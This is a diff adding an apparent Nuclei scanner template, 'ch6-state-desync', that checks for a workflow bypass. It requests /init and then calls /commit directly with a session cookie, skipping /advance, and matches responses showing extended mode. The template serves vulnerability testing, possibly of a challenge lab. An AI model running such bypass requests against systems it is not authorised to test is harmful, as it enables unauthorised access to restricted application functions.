@@ -1,0 +1,28 @@
+id: ch6-state-desync
+
+info:
+  name: Workflow Bypass via State Desynchronization
+  author: venkat
+  severity: high
+  description: |
+    The application allows access to extended functionality
+    by directly calling /commit without completing /advance,
+    resulting in a workflow bypass.
+
+requests:
+  - raw:
+      - |
+        GET /init HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        GET /commit HTTP/1.1
+        Host: {{Hostname}}
+        Cookie: sid={{cookie.sid}}
+
+    matchers:
+      - type: word
+        words:
+          - '"mode":"extended"'
+          - '"ops":3'
+        condition: and
